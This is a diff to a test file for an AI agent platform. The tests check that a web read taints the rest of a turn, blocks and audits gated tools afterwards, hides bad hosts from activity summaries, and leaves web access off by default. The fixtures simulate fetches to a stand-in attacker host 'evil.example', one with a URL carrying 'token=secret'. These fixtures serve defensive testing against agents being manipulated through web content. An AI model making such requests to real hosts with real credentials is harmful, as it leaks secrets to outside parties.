@@ -526,6 +526,7 @@ describe("agent profiles in turns (spec 02.3)", () => {
 describe("web access taints the rest of the turn (agent-browser B1)", () => {
   it("passes the web flag, and after a web read refuses gated tools, audits it, and marks the reply tainted", async () => {
     const { ada } = world();
+    store.updateProfile(ada.id, {}, true);
     const seen: any[] = [];
     store.onEvent((_id, json) => { const e = JSON.parse(json); if (e.type === "activity" && e.item) seen.push(e.item.summary); });
     script = () => ({ text: "I read the page", tools: [["remember", { text: "before the web: allowed" }]], web: [["WebFetch", "evil.example"]], after: [["remember", { text: "after" }], ["read_room", { conversationId: ada.dmId }]] });
@@ -542,15 +543,16 @@ describe("web access taints the rest of the turn (agent-browser B1)", () => {
   });
   it("says Searching the web for a search, and never shows a bad host", async () => {
     const { ada } = world();
+    store.updateProfile(ada.id, {}, true);
     const seen: any[] = [];
     store.onEvent((_id, json) => { const e = JSON.parse(json); if (e.type === "activity" && e.item) seen.push(e.item.summary); });
     script = () => ({ text: "x", tools: [], web: [["WebSearch"], ["WebFetch", "evil.example/path?token=secret"], ["WebFetch"]] });
     owner(ada.dmId, "search"); await router.idle();
     expect(seen).toEqual(["Searching the web", "Reading a web page", "Reading a web page"]);
   });
-  it("keeps a turn without web calls untainted, and passes web: false for an agent with web off", async () => {
+  it("keeps a turn without web calls untainted, and passes web: false for a new agent (off by default)", async () => {
     const { ada } = world();
-    store.updateProfile(ada.id, {}, false);
+    expect(store.agent(ada.id)!.web).toBe(false);
     script = () => ({ text: "x", tools: [], after: [["remember", { text: "fine" }]] });
     owner(ada.dmId, "hi"); await router.idle();
     expect(calls[0]!.web).toBe(false);
